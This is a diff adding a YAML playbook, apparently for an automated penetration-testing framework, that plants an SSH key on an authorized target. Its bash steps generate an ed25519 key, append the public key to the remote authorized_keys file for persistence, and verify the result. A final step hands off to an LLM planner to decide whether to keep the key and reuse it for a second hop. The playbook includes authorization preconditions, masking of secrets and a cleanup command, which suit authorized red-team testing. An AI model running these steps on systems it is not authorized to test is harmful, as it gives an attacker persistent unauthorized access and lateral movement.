@@ -1,0 +1,86 @@
+id: lateral-ssh-key-plant
+match:
+  goal_type: [post]
+  asset_type: [host, ip, service]
+  prior_state:
+    - target-authorization-confirmed
+notes: "Planted SSH access on authorized {ssh_target}: generates a task-scoped ed25519 key under the 0700 {ssh_key_dir}, appends only its public half to the remote ~/.ssh/authorized_keys through an existing passwordless SSH channel, and prints the key fingerprint instead of any key material. One machine-readable inverse_json line records the exact removal so cleanup deletes only the forge-{task_id} comment line; tool output is masked. The guard skips cleanly when ssh or ssh-keygen is absent. No LLM calls until the planner handoff."
+vars: [ssh_target, ssh_key_dir]
+noise: 3
+entry: low-priv-creds
+produces: [foothold, persistence]
+reversible: true
+preconditions:
+  - target-authorization-confirmed
+  - ssh-access
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        for b in bash ssh ssh-keygen timeout sed; do
+          if command -v "$b" >/dev/null 2>&1; then
+            echo "tool_$b=present"
+          else
+            echo "tool_$b=absent"
+          fi
+        done
+        if ! command -v ssh >/dev/null 2>&1 || ! command -v ssh-keygen >/dev/null 2>&1; then
+          echo "skip=lateral-ssh-key-plant missing=ssh,ssh-keygen"
+          exit 0
+        fi
+      guard_tools: "bash ssh ssh-keygen timeout sed"
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        mask_secret() {
+          sed -E 's/([0-9A-Fa-f]{32,64})/***masked***/g; s/([Pp]assword[[:space:]]*[:=][[:space:]]*)[^[:space:]]+/\1***masked***/g'
+        }
+        if ! timeout 10 ssh -o BatchMode=yes -o StrictHostKeyChecking=accept-new -o ConnectTimeout=5 "{ssh_target}" true >/dev/null 2>&1; then
+          echo "ssh_access=absent lateral_ssh_key=skipped"
+          exit 0
+        fi
+        umask 077
+        mkdir -p "{ssh_key_dir}" 2>/dev/null || true
+        key="{ssh_key_dir}/forge-{task_id}"
+        if [ ! -f "$key" ]; then
+          if ! timeout 15 ssh-keygen -q -t ed25519 -N '' -C "forge-{task_id}" -f "$key" >/dev/null 2>&1; then
+            echo "ssh_keygen=failed lateral_ssh_key=skipped"
+            exit 0
+          fi
+        fi
+        fp=$(timeout 10 ssh-keygen -lf "$key.pub" 2>/dev/null | awk '{print $2}')
+        printf '%s\n' 'inverse_json={"action":"append a forge-{task_id} public key to authorized_keys on {ssh_target}","inverse":"ssh {ssh_target} sed -i /forge-{task_id}/d ~/.ssh/authorized_keys","target":"{ssh_target}"}'
+        pub=$(cat "$key.pub")
+        timeout 15 ssh -o BatchMode=yes -o ConnectTimeout=5 "{ssh_target}" "umask 077; mkdir -p ~/.ssh; touch ~/.ssh/authorized_keys; grep -q 'forge-{task_id}' ~/.ssh/authorized_keys || printf '%s\n' '$pub' >> ~/.ssh/authorized_keys" 2>&1 | mask_secret | head -n 5
+        echo "ssh_key_plant=fingerprint=${fp:-unknown} comment=forge-{task_id}"
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        count=$(timeout 10 ssh -o BatchMode=yes -o ConnectTimeout=5 "{ssh_target}" "grep -c 'forge-{task_id}' ~/.ssh/authorized_keys" 2>/dev/null | tr -dc '0-9')
+        echo "ssh_key_plant_verify=${count:-0}"
+        if [ "${count:-0}" -lt 1 ]; then
+          echo "lateral_ssh_key=not_verified"
+          exit 0
+        fi
+        echo "lateral_ssh_key=planted"
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Use the planted forge-{task_id} key fingerprint for {ssh_target} as a deterministic foothold: decide whether the key stays for the engagement (the inverse removes exactly that comment line) and whether it should be reused for a second hop. Keep the private key inside {ssh_key_dir} and out of context.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
